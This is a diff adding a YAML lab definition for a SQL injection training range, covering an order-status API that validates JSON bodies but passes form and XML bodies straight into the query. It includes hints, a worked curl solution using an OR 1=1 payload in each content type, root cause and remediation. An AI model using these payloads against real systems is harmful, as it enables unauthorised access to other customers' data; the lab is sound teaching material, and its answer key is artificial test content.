@@ -1,0 +1,95 @@
+# REST-04 — Order lookup in another content type
+# Lab data for SQLi Range. The academy and the shop load the catalogue from these files; validators,
+# exploits and the vulnerable/secure implementations stay in services/nexamart.
+# Text fields may contain authored HTML. Placeholders filled per instance: {collab}, {marker},
+# {threshold}, {cap}.
+id: REST-04
+order: 27
+title: Order lookup in another content type
+category: rest-api
+technique: where
+api: rest
+difficulty: Intermediate
+engine: mysql
+optional: false
+cwe:
+- CWE-89
+summary: JSON bodies are validated; the same endpoint's form and XML bodies are not.
+scenario: >-
+  Couriers and parcel lockers check order status with an order number and the delivery postal code. The apps send
+  JSON, which the API checks against the schema in its OpenAPI document. Older courier handhelds post forms and the
+  parcel-locker integration posts XML, and those two parsers hand their values straight to the query.
+objective: >-
+  Make the order-status endpoint return the orders of at least five other customers.
+application:
+  feature: api.orders.status
+  feature_name: Mobile API order status (JSON, form or XML)
+  route: POST /api/v2/orders/status
+  parameter: order_number, postal_code (form or XML body)
+  query_context: String literals in WHERE o.order_number = '…' AND o.ship_postal_code = '…'
+  verbose_errors: false
+  entry_point: /api/v2/orders/status
+completion:
+  validator: multi_customer_rows
+  condition: The order-status endpoint returned orders that belong to at least five other customers.
+  evidence: The order numbers in the result rows are looked up and their owners counted.
+prerequisites:
+- curl, or Burp Suite with the traffic of the tab the Launch button opened.
+- WHR-04 helps.
+learning_objectives:
+- Switch an endpoint between JSON, form and XML bodies to reach a parser with weaker checks.
+- See why validation has to cover every representation an endpoint accepts.
+accounts: []
+hints:
+- A JSON body with a quote in <code>order_number</code> gets a 422 that quotes the schema. The check runs before the query.
+- The Developers page says which other formats the order status takes, and from whom.
+- 'Send the same two fields as <code>application/x-www-form-urlencoded</code> (or as XML: <code>&lt;orderNumber&gt;</code>, <code>&lt;postalCode&gt;</code>).'
+solution:
+  walkthrough:
+  - text: >-
+      Launch the lab and copy the shop tab's <code>nexamart_session</code> cookie. Every request below sends it:
+      without it the API answers from the live store, not your lab.
+    code: |-
+      SHOP=http://127.0.0.1:8380
+      C='nexamart_session=<your cookie value>'
+  - text: 'JSON is checked against the schema: a quote is refused with 422 before any SQL runs.'
+    code: |-
+      curl -s -b "$C" -H 'Content-Type: application/json' -d '{"order_number": "NX-1001", "postal_code": "02139"}' "$SHOP/api/v2/orders/status"
+      curl -s -b "$C" -H 'Content-Type: application/json' -d '{"order_number": "x'"'"' OR 1=1-- -", "postal_code": "02139"}' "$SHOP/api/v2/orders/status"
+  - text: 'The Developers page says order status also accepts form posts and XML. As a form, the same value reaches the query:'
+    code: curl -s -b "$C" --data-urlencode "order_number=x' OR 1=1-- -" --data-urlencode "postal_code=00000" "$SHOP/api/v2/orders/status"
+  - text: 'Or as XML:'
+    code: |-
+      curl -s -b "$C" -H 'Content-Type: application/xml' --data-binary @- "$SHOP/api/v2/orders/status" <<'XML'
+      <orderStatusRequest><orderNumber>x' OR 1=1-- -</orderNumber><postalCode>00000</postalCode></orderStatusRequest>
+      XML
+  - text: Fifty orders from many different customers come back. Solved.
+source_to_sink:
+- 'Source: order_number and postal_code (form or XML body) — sent to POST /api/v2/orders/status.'
+- 'Feature: Mobile API order status (JSON, form or XML).'
+- >-
+  While this lab runs in vulnerable mode the API dispatches to order_status() in vulnerable/api_rest.py; otherwise
+  the parameterised order_status() runs.
+- >-
+  Sink: the values are concatenated into the SQL text (String literals in WHERE o.order_number = '…' AND
+  o.ship_postal_code = '…') and executed by Database.raw() on MySQL 8, as this lab's own least-privilege account.
+- 'Observed: The order-status endpoint returned orders that belong to at least five other customers.'
+root_cause: >-
+  The query is built from strings, and the only thing that kept it safe was the schema check on JSON bodies. The
+  form and XML branches of the same handler skip that check, so switching the Content-Type reaches the query with
+  any value.
+remediation: >-
+  Pass both values as driver parameters (%s placeholders), as order_status() in repositories/api.py does; then the
+  format no longer matters. Validate after parsing, once, for every content type the endpoint accepts, and refuse
+  content types it does not need. Defence in depth: a least-privilege database account per application, statement
+  timeouts and generic error answers.
+reset:
+  procedure: drops this lab's database and its database account, clones a fresh copy from the MySQL 8 template,
+    creates a new least-privilege account and writes newly randomised secrets. The instance's generation number
+    goes up, so any shop session still bound to the old instance is signed out. Your progress record (solved before,
+    hints, solution viewed) is kept.
+code:
+  vulnerability: NXV-REST-04
+  vulnerable: nexamart.storefront.vulnerable.api_rest.order_status
+  secure: nexamart.storefront.repositories.api.order_status
+regression_test: tests/test_labs.py::x_rest04
